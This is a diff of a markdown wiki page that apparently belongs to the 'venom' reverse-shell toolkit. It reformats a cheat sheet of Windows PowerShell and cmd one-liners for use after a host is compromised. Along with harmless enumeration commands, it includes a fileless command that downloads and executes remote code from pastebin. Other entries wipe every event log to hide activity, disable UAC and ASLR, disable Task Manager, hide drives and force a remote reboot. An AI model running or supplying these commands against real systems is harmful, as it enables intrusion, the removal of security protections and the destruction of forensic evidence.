@@ -24,6 +24,10 @@
 
     Get-LocalUser|Select-Object Name,Enabled,Description
 
+⭕ List last logon 🔑 **Privileges:** UserLand
+
+    Get-LocalUser | ft Name,Enabled,LastLogon
+
 ⭕ Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges:** UserLand
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
@@ -111,13 +115,17 @@
 
 ### :octocat: FileSystem
 
+⭕ Print Working Directory 🔑 **Privileges:** UserLand
+
+    pwd
+
 ⭕ Hidde file with 'system' attribute 🔑 **Privileges:** UserLand
 
-    cmd /c attrib +H +S C:\path\to\your\file.doc /S /D
+    cmd /c attrib +H +S C:\path\to\your\file.doc
 
 ⭕ Un-Hidde file with 'system' attribute 🔑 **Privileges:** UserLand
 
-    cmd /c attrib -H -S C:\path\to\your\file.doc /S /D
+    cmd /c attrib -H -S C:\path\to\your\file.doc
 
 ⭕ List hidden files recursive 🔑 **Privileges:** UserLand
 
@@ -127,27 +135,73 @@
 
     cmd /c dir /r
 
-|cmdline|Description|
-|---|---|
-|pwd|Print Working Directory|
-|Get-EventLog -List|List all event logs|
-|Get-LocalUser \| ft Name,Enabled,LastLogon|List last logon|
-|Get-Content FileName.txt|Read FileName.txt text file on terminal|
-|cmd /c type FileName.txt|Read FileName.txt text file on terminal|
-|Get-CimInstance Win32_StartupCommand \| select Name, command, Location, User|Startup Commands|
-|Get-EventLog -LogName "System" -newest 10|List last 10 system eventlogs|
-|Get-EventLog -LogName "Security" -newest 10|List last 10 Security eventlogs|
-|Get-EventLog -LogName "Windows Powershell" -newest 10|List last 10 powershell eventlogs|
-|Get-ChildItem "C:\Program Files", "C:\Program Files (x86)" \| ft Parent,Name,LastWriteTime|Installed Software Directories|
-|wevtutil el \| Foreach-Object {wevtutil cl "$_"}|Clear windows event logs (admin privs)|
-|cmd /R shutdown /r /c "my shutdown msg" /t 10|shutdown remote pc in 10 seconds|
-|Get-PSDrive -PSProvider 'FileSystem'\|Select-Object Name,Used,Free,Root\|Format-Table|List Remote-Host Drives Available|
-|Set-Itemproperty -path 'HKLM:\Software\Microsoft\Windows\CurrentVersion\policies\system' -Name 'EnableLUA' -value 0 -Force|Disable remote UAC|
-|Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force|Disable ASLR|
-|$disable = (([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($disable){cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f;cmd /R taskkill /F /IM explorer.exe;start explorer.exe;write-host "[*] Disable Task Manager => success .." -ForeGroundColor Green}Else{write-host "   [fail] Client Admin Privileges Required (run as administrator)" -ForeGroundColor Red -BackGroundColor Black}|Disable Task Manager|
-|$enable = (([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($enable){cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 0 /f;cmd /R taskkill /F /IM explorer.exe;start explorer.exe;write-host "[*] enable Task Manager => success .." -ForeGroundColor Green}Else{write-host "[fail] Client Admin Privileges Required (run as administrator)" -ForeGroundColor Red -BackGroundColor Black}|Enable Task Manager|
-|$hidde = (([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($hidde){cmd /R reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer /v NoDrives /t REG_DWORD /d 67108863 /f;cmd /R taskkill /F /IM explorer.exe;start explorer.exe;write-host "[*] Disable drives => success .." -ForeGroundColor Green}Else{write-host "[fail] Client Admin Privileges Required (run as administrator)" -ForeGroundColor Red -BackGroundColor Black}|Hidde Drives from explorer|
-|$show = (([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($show){Remove-Itemproperty -path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\policies\Explorer' -Name 'NoDrives' -Force;cmd /R taskkill /F /IM explorer.exe;start explorer.exe;write-host "[*] enable drives => success .." -ForeGroundColor Green}Else{write-host "   [fail] Client Admin Privileges Required (run as administrator)" -ForeGroundColor Red -BackGroundColor Black}|Show Drives on explorer|
+⭕ List all event logs 🔑 **Privileges:** UserLand
+
+    Get-EventLog -List
+
+⭕ Read FileName.txt text file on terminal (PS) 🔑 **Privileges:** UserLand
+
+    Get-Content FileName.tx
+
+⭕ Read FileName.txt text file on terminal (cmd) 🔑 **Privileges:** UserLand
+
+    cmd /c type FileName.txt
+
+⭕ List startup entrys 🔑 **Privileges:** UserLand
+
+    Get-CimInstance Win32_StartupCommand | Select Name, command, Location, User
+
+⭕ List last 10 system eventlogs 🔑 **Privileges:** UserLand
+
+    Get-EventLog -LogName "System" -newest 10
+
+⭕ List last 10 security eventlogs 🔑 **Privileges:** UserLand
+
+    Get-EventLog -LogName "Security" -newest 10
+
+⭕ List last 10 Powershell eventlogs 🔑 **Privileges:** UserLand
+
+    Get-EventLog -LogName "Windows Powershell" -newest 10
+
+⭕ List Installed Software 🔑 **Privileges:** UserLand
+
+    Get-ChildItem "C:\Program Files", "C:\Program Files (x86)" | ft Parent,Name,LastWriteTime
+
+⭕ Shutdown remote pc in 10 seconds 🔑 **Privileges:** UserLand
+
+    cmd /R shutdown /r /c "my shutdown msg" /t 10
+
+⭕ List Host Drives Available 🔑 **Privileges:** UserLand
+
+    Get-PSDrive -PSProvider 'FileSystem'|Select-Object Name,Used,Free,Root|Format-Table
+
+⭕ Hidde Drives from explorer 🔑 **Privileges:** UserLand
+
+    cmd /c reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer /v NoDrives /t REG_DWORD /d 67108863 /f;cmd /c taskkill /F /IM explorer.exe;start explorer.exe
+
+⭕ Show Drives on explorer 🔑 **Privileges:** UserLand
+
+    Remove-Itemproperty -path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\policies\Explorer' -Name 'NoDrives' -Force;cmd /c taskkill /F /IM explorer.exe;start explorer.exe
+
+⭕ Clear windows event logs 🔑 **Privileges:** Administrator
+
+    wevtutil el | Foreach-Object {wevtutil cl "$_"}
+
+⭕ Disable remote UAC 🔑 **Privileges:** Administrator
+
+    Set-Itemproperty -path 'HKLM:\Software\Microsoft\Windows\CurrentVersion\policies\system' -Name 'EnableLUA' -value 0 -Force
+
+⭕ Disable remote ASLR 🔑 **Privileges:** Administrator
+
+    Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force
+
+⭕ Disable Task Manager 🔑 **Privileges:** Administrator
+
+    cmd /c REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f;cmd /c taskkill /F /IM explorer.exe;start explorer.exe
+
+⭕ Enable Task Manager 🔑 **Privileges:** Administrator
+
+    cmd /c REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 0 /f;cmd /c taskkill /F /IM explorer.exe;start explorer.exe
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
